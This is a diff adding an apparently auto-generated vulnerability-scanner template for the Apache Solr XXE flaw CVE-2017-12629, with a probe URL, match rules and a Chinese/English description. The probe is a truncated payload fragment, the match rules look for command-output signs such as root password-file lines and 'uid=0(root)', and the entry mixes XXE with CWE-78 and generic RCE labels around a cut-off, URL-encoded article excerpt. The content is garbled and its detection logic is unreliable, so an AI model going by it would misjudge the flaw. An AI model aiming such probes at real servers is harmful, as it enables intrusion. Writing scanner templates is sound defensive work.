@@ -1,0 +1,84 @@
+Id:
+VulnIde: 'vuln-Tss-3620'
+Name: 'Apache Solr XXE 漏洞 CVE-2017-12629'
+CVEId: 'CVE-2017-12629'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/solr/demo/selectq={!xmlparser'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr XXE 漏洞 CVE-2017-12629
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 data-lake-id="65ac794497cd35d70ea9e6ef8847fc49"%3EApache Solr XXE 漏洞 CVE-2017-12629%3C/h1%3E%3Ch2 data-lake-id="fbe35c1d46eed5751b1cc0bf9301ce71"%3E漏洞描述%3C/h2%3E%3Cp data-lake-id="eb0a8d2facf3daf69b6bb9c17fdee956"%3EApache Solr 是一个开源的搜索服务器。Solr 使用 Java 语言开发，主要基于 HTTP 和 Apache Lucene 实现。原理大致是文档通过Http利用XML加到一个搜索集合中。查询该集合也是通过 http收到一个XML/JSON响应来实现。此次7.1.0之前版本总共爆出两个漏洞：XML实体扩展漏洞（XXE）和远程命令执行漏洞（RCE）。%3C/p%3E%3Ch2 data-lake-id="06010b847029fcac804b800f5497f649"%3E影响版本%3C/h2%3E%3Cp data-lake-id="140856d50eb0f44d8adcf95a8377aebc"%3EApache Solr < 7.1 Apache Lucene < 7.%3C/p%3E%3Ch3 data-lake-id="7497d09e9512dd874d181856b1fddf81"%3E环境搭建%3C/h3%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttps://github.com/vulhub/vulhub.git
+  cd vulhub/solr/CVE-2017-12629-XXE
+  docker-compose build
+  docker-compose up -d%3C/pre%3E%3Ch2 data-lake-id="d8baceda0b7011d9613978c6f3cc9424"%3E漏洞复现%3C/h2%3E%3Ch3 id="dnslog" data-lake-id="3d5eb55b09756e22d05ac577d0505f12"%3EDnslog%3C/h3%3E%3Cp data-lake-id="4fb2ac488d7163f36ecb229826c273e1"%3E先请求url地址获取 core 内容 %3C/p%3E
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-1336）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=101336
+  https://github.com/vulhub/vulhub.git
+  https://github.com/PeiQi0
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr XXE 漏洞 CVE-2017-12629
+    Description: |
+      【语料描述】Apache Solr XXE 漏洞 CVE-2017-12629
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch1 data-lake-id="65ac794497cd35d70ea9e6ef8847fc49"%3EApache Solr XXE 漏洞 CVE-2017-12629%3C/h1%3E%3Ch2 data-lake-id="fbe35c1d46eed5751b1cc0bf9301ce71"%3E漏洞描述%3C/h2%3E%3Cp data-lake-id="eb0a8d2facf3daf69b6bb9c17fdee956"%3EApache Solr 是一个开源的搜索服务器。Solr 使用 Java 语言开发，主要基于 HTTP 和 Apache Lucene 实现。原理大致是文档通过Http利用XML加到一个搜索集合中。查询该集合也是通过 http收到一个XML/JSON响应来实现。此次7.1.0之前版本总共爆出两个漏洞：XML实体扩展漏洞（XXE）和远程命令执行漏洞（RCE）。%3C/p%3E%3Ch2 data-lake-id="06010b847029fcac804b800f5497f649"%3E影响版本%3C/h2%3E%3Cp data-lake-id="140856d50eb0f44d8adcf95a8377aebc"%3EApache Solr < 7.1 Apache Lucene < 7.%3C/p%3E%3Ch3 data-lake-id="7497d09e9512dd874d181856b1fddf81"%3E环境搭建%3C/h3%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttps://github.com/vulhub/vulhub.git
+      cd vulhub/solr/CVE-2017-12629-XXE
+      docker-compose build
+      docker-compose up -d%3C/pre%3E%3Ch2 data-lake-id="d8baceda0b7011d9613978c6f3cc9424"%3E漏洞复现%3C/h2%3E%3Ch3 id="dnslog" data-lake-id="3d5eb55b09756e22d05ac577d0505f12"%3EDnslog%3C/h3%3E%3Cp data-lake-id="4fb2ac488d7163f36ecb229826c273e1"%3E先请求url地址获取 core 内容 %3C/p%3E
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-1336）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-1336)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-1336). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
